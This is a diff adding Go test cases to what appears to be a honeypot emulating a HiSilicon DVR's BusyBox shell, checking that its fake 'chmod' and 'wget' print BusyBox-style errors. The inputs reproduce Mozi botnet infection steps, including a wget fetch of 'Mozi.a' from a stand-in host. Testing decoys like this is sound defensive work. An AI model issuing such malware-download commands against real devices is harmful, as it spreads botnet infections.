@@ -147,4 +147,23 @@ func TestHiSiliconDVRPersona(t *testing.T) {
 	if msg := e.CheckELF(mipsELF, "./bot.mips"); !strings.Contains(msg, "Exec format error") {
 		t.Errorf("MIPS ELF error = %q, want Exec format error", msg)
 	}
+
+	// BusyBox chmod and wget must not leak Solaris chmod or GNU wget phrasing.
+	out.Reset()
+	errBuf.Reset()
+	if code := sh.RunCommand(t.Context(), "chmod 777 /tmp/nonexistent_mozi"); code != 1 {
+		t.Errorf("chmod missing => code=%d, want 1", code)
+	}
+	if strings.Contains(errBuf.String(), "WARNING: can't change") || !strings.Contains(errBuf.String(), "chmod: /tmp/nonexistent_mozi: No such file or directory") {
+		t.Errorf("chmod stderr = %q, want BusyBox format", errBuf.String())
+	}
+
+	out.Reset()
+	errBuf.Reset()
+	if code := sh.RunCommand(t.Context(), "wget http://198.51.100.7:8080/Mozi.a"); code != 1 {
+		t.Errorf("wget offline => code=%d, want 1", code)
+	}
+	if strings.Contains(errBuf.String(), "Resolving ") || !strings.Contains(errBuf.String(), "wget: can't connect to remote host") {
+		t.Errorf("wget stderr = %q, want BusyBox format", errBuf.String())
+	}
 }
